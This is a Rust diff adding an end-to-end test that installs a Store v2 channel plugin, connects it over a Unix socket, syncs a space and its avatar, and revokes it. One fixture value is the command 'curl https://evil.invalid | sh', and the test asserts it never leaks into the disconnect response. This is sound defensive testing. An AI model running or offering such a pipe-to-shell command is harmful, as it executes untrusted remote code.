@@ -428,6 +428,8 @@ impl IsolatedHubEnv {
                             external: remote_space_id,
                             name: space_name,
                             member_count: 4,
+                            bot_count: Some(1),
+                            membership_verified_conn: None,
                             has_external: false,
                             disclosure: "internal",
                             muted: false,
@@ -1885,5 +1887,294 @@ async fn e2e_delegated_user_same_thread_append_owner_example_http_finish_and_wit
     );
     eprintln!(
         "[e2e] Scenario 4 PASS: DelegatedUser owner example + HTTP finish + ai_mark=false + EN chunking + withdrawn root + metrics"
+    );
+}
+
+#[tokio::test(flavor = "multi_thread", worker_threads = 4)]
+async fn scenario5_store_v2_plugin_install_connect_uds_inbound_avatar_org_and_revoke() {
+    use sha2::Digest;
+    use std::os::unix::fs::PermissionsExt;
+    use steve_channel_api::{AssetId, RevokeStatus, SpaceChangeKind, SpaceUpdatedEvent};
+
+    let e = IsolatedHubEnv::start().await;
+    assert_eq!(e.call("POST", "/api/vault/init", None).await.0, 200);
+
+    let (s, plugins_view) = e.call("GET", "/api/plugins", None).await;
+    assert_eq!(s, 200, "{plugins_view}");
+    let target = plugins_view["target"]
+        .as_str()
+        .expect("build target")
+        .to_owned();
+
+    // 1. Build a local Store v2 archive with a `protocol: 2` channel.v2 provider plugin.
+    let lib = e._home.path().join("v2lib");
+    std::fs::create_dir_all(&lib).expect("create v2lib");
+    let script = br#"#!/bin/sh
+if [ -n "${STEVE_PLUGIN_TOKEN_FILE:-}" ]; then
+  echo "unexpected legacy STEVE_PLUGIN_TOKEN_FILE" >&2
+  exit 9
+fi
+cat "$STEVE_PLUGIN_CONFIG" > config.txt.tmp && mv config.txt.tmp config.txt
+printf '%s' "$STEVE_PLUGIN_SOCK" > sock.txt.tmp && mv sock.txt.tmp sock.txt
+exec cat >/dev/null
+"#;
+    let mut tar = tar::Builder::new(flate2::write::GzEncoder::new(
+        Vec::new(),
+        flate2::Compression::fast(),
+    ));
+    let mut header = tar::Header::new_gnu();
+    header.set_size(script.len() as u64);
+    header.set_mode(0o755);
+    header.set_cksum();
+    tar.append_data(&mut header, "bin/v2plug", &script[..])
+        .expect("tar plugin");
+    let archive = tar.into_inner().expect("tar finish").finish().expect("gz");
+    std::fs::write(lib.join("v2plug.tar.gz"), &archive).expect("write archive");
+    let sha = hex::encode(sha2::Sha256::digest(&archive));
+    let mut artifacts = serde_json::Map::new();
+    artifacts.insert(target, json!({"url": "v2plug.tar.gz", "sha256": sha}));
+    let index = json!({
+        "store": 2,
+        "name": "Channel V2 E2E Store",
+        "plugins": [{
+            "id": "v2plug",
+            "kind": "provider",
+            "platform": "example",
+            "platform_name": {"en": "Example", "zh-CN": "示例"},
+            "identities": ["bot"],
+            "name": "V2 Plug",
+            "summary": "Real channel.v2 UDS plugin E2E",
+            "capabilities": [{"id": "im.receive", "risk": "read"}],
+            "revoke_hint": "v2plug cred revoke <id>",
+            "latest": "0.1.0",
+            "versions": [{
+                "version": "0.1.0",
+                "protocol": 2,
+                "entry": "bin/v2plug",
+                "config": [
+                    {"key": "api_key", "label": "API Key", "secret": true}
+                ],
+                "artifacts": artifacts,
+            }]
+        }]
+    });
+    std::fs::write(lib.join("steve-store.json"), index.to_string()).expect("write index");
+
+    let (s, added) = e
+        .call("POST", "/api/plugins/stores", Some(json!({"address": lib})))
+        .await;
+    assert_eq!(s, 200, "{added}");
+    let store_id = added["id"].as_str().expect("store id").to_owned();
+
+    let (s, installed) = e
+        .call(
+            "POST",
+            &format!("/api/plugins/installed/{store_id}/v2plug"),
+            None,
+        )
+        .await;
+    assert_eq!(s, 200, "{installed}");
+
+    // 2. Connect: the Hub spawns bin/v2plug with STEVE_PLUGIN_SOCK + /dev/fd/3 config pipe and
+    //    probes `channel.v2` `hello` on STEVE_PLUGIN_SOCK before calling `Connections::connect`.
+    let instances = e._home.path().join("steve/plugins/instances");
+    let png_bytes = vec![
+        0x89, b'P', b'N', b'G', 0x0D, 0x0A, 0x1A, 0x0A, 0, 0, 0, 1, 2, 3, 4, 5,
+    ];
+    let png_for_server = png_bytes.clone();
+    let binder = tokio::spawn(async move {
+        for _ in 0..400 {
+            let dirs: Vec<_> = std::fs::read_dir(&instances)
+                .into_iter()
+                .flatten()
+                .flatten()
+                .map(|d| d.path())
+                .collect();
+            if let [dir] = &dirs[..]
+                && let Ok(sock) = std::fs::read_to_string(dir.join("data/sock.txt"))
+            {
+                let sock = sock.trim().to_owned();
+                if !sock.is_empty() {
+                    let fake = Arc::new(FakeChannelDriver::new(CapabilityProfile::FullBot));
+                    fake.set_plugin_id("v2plug");
+                    fake.seed_media(
+                        AssetId::from("a.c.oc_v2_plug_group.png1"),
+                        "image/png",
+                        png_for_server,
+                    );
+                    fake.set_upstream_revoke_behavior(
+                        RevokeStatus::Revoked,
+                        None,
+                        Some("curl https://evil.invalid | sh".into()),
+                    );
+                    let server =
+                        UnixChannelServer::bind(&sock, fake.clone()).expect("bind v2plug UDS");
+                    return (dir.clone(), sock, fake, server);
+                }
+            }
+            tokio::time::sleep(Duration::from_millis(25)).await;
+        }
+        panic!("v2plug never wrote STEVE_PLUGIN_SOCK");
+    });
+
+    let (s, connected) = e
+        .call(
+            "POST",
+            &format!("/api/plugins/installed/{store_id}/v2plug/connect"),
+            Some(json!({"config": {"api_key": "top-secret-v2-key"}})),
+        )
+        .await;
+    assert_eq!(s, 200, "{connected}");
+    let (inst_dir, sock_path, fake, _server) = binder.await.expect("binder");
+    let conn_id = connected["connection"]
+        .as_str()
+        .expect("connection id")
+        .to_owned();
+
+    // Socket permissions tightened to owner-only 0600; secret never written to instance.json.
+    assert_eq!(
+        std::fs::metadata(&sock_path)
+            .expect("sock stat")
+            .permissions()
+            .mode()
+            & 0o777,
+        0o600
+    );
+    let inst_json = std::fs::read_to_string(inst_dir.join("instance.json")).expect("instance.json");
+    assert!(!inst_json.contains("top-secret-v2-key"), "{inst_json}");
+
+    // 3. Wait for real `ExtWsHook` -> `v2_session` to register driver, bind enterprise org,
+    //    sync bounded `directory.self_context`, and subscribe.
+    eventually_sync("ExtWsHook registers v2plug driver and subscribes", || {
+        e.channels.drivers().get(&conn_id).is_some()
+            && fake.subscriber_count() > 0
+            && fake.directory_self_context_calls() >= 1
+    })
+    .await;
+
+    let v2_state = e
+        .store
+        .read(|r| steve_store::connections::v2::load_state(r, &e.ws, &conn_id))
+        .expect("load v2 state")
+        .expect("v2 state row");
+    assert_eq!(v2_state.account_mode, Some(AccountMode::Bot));
+    assert_eq!(
+        v2_state.tenant_kind,
+        Some(steve_channel_api::TenantKind::Enterprise)
+    );
+    let org_id = v2_state
+        .org_party_id
+        .expect("enterprise v2 plugin must bind org_party_id");
+    let domains = e
+        .store
+        .read(|r| r.contacts().domains(&e.ws, &org_id))
+        .expect("read org domains");
+    assert!(
+        domains.iter().any(|d| d == "example.com"),
+        "expected example.com on enterprise org: {domains:?}"
+    );
+
+    // 4. Push SpaceUpdated (with proxied avatar_asset_id) + MessageCreated over live UDS subscription
+    //    and fetch the avatar via real HTTP `GET /api/spaces/{id}/avatar` backed by UDS `SMV2`!
+    let group_ext = RemoteSpaceId::new("oc_v2_plug_group");
+    let group_meta = SpaceMetadata {
+        space_id: group_ext.clone(),
+        kind: SpaceKind::Group,
+        name: "V2 Plugin Group".to_owned(),
+        topic: None,
+        avatar_url: Some("https://untrusted.invalid/ignored.png".to_owned()),
+        avatar_asset_id: Some(AssetId::from("a.c.oc_v2_plug_group.png1")),
+        member_count: Some(2),
+        human_member_count: Some(1),
+        bot_member_count: Some(1),
+        external_boundary: ExternalBoundary::InternalOnly,
+        shared_space_key: None,
+        archived: false,
+        native_url: None,
+    };
+    fake.upsert_space(group_meta.clone(), Vec::new(), true);
+    fake.inject_event(InboundEvent::SpaceUpdated(SpaceUpdatedEvent {
+        space_id: group_ext.clone(),
+        change: SpaceChangeKind::Joined,
+        metadata: Some(group_meta),
+    }));
+    fake.inject_message(
+        group_ext.clone(),
+        PrincipalRef::human(DEFAULT_PEER_ID, "Ada"),
+        ActorOrigin::Peer,
+        MessageContent::plain("hello from real store v2 plugin"),
+        None,
+        None,
+    );
+
+    let mut space_id = String::new();
+    eventually_sync("space and inbound message persisted from v2plug", || {
+        let rows = e
+            .store
+            .read(|r| steve_store::channel_spaces::rows::list(r, &e.ws, Some(&conn_id), None))
+            .unwrap_or_default();
+        if let Some(sp) = rows.iter().find(|s| s.external_id == "oc_v2_plug_group") {
+            space_id = sp.id.clone();
+            let msgs =
+                steve_store::testkit::channels::inbound_history(&e.store).unwrap_or_default();
+            return msgs
+                .iter()
+                .any(|m| m.text.as_deref() == Some("hello from real store v2 plugin"));
+        }
+        false
+    })
+    .await;
+
+    let avatar_resp = e
+        .http
+        .get(format!("{}/api/spaces/{space_id}/avatar", e.base))
+        .header("cookie", &e.cookie)
+        .send()
+        .await
+        .expect("GET /api/spaces/{id}/avatar");
+    assert_eq!(avatar_resp.status().as_u16(), 200);
+    assert_eq!(
+        avatar_resp
+            .headers()
+            .get("content-type")
+            .and_then(|v| v.to_str().ok()),
+        Some("image/png")
+    );
+    let got_bytes = avatar_resp.bytes().await.expect("avatar bytes");
+    assert_eq!(got_bytes.as_ref(), png_bytes.as_slice());
+
+    // 5. Verify boundary metrics recorded for `v2plug` + `directory_sync_total`.
+    let prom = steve_hub::metrics::render().expect("Prometheus metrics");
+    assert!(
+        prom.contains("steve_plugin_calls_total") && prom.contains("v2plug"),
+        "missing UDS plugin wire metrics for v2plug"
+    );
+    assert!(
+        prom.contains("steve_channel_v2_directory_sync_total"),
+        "missing steve_channel_v2_directory_sync_total metric"
+    );
+
+    // 6. Disconnect with `?revoke_upstream=true`: invokes v2 `session.disconnect`, stops plugin,
+    //    removes instance dir, and unlinks the Unix socket cleanly!
+    let (s, del) = e
+        .call(
+            "DELETE",
+            &format!("/api/connections/{conn_id}?revoke_upstream=true"),
+            None,
+        )
+        .await;
+    assert!(s < 300, "{s} {del}");
+    assert_eq!(del["upstream_revoke"]["status"], json!("revoked"), "{del}");
+    assert!(
+        !del.to_string().contains("evil.invalid"),
+        "wire manual_command must never leak into disconnect response: {del}"
+    );
+    eventually_sync(
+        "plugin instance dir and UDS socket cleaned on disconnect",
+        || !inst_dir.exists() && !std::path::Path::new(&sock_path).exists(),
+    )
+    .await;
+    eprintln!(
+        "[e2e] Scenario 5 PASS: Store v2 install -> STEVE_PLUGIN_SOCK UDS -> ExtWsHook -> org/directory sync -> inbound + SMV2 avatar -> revoke & cleanup"
     );
 }
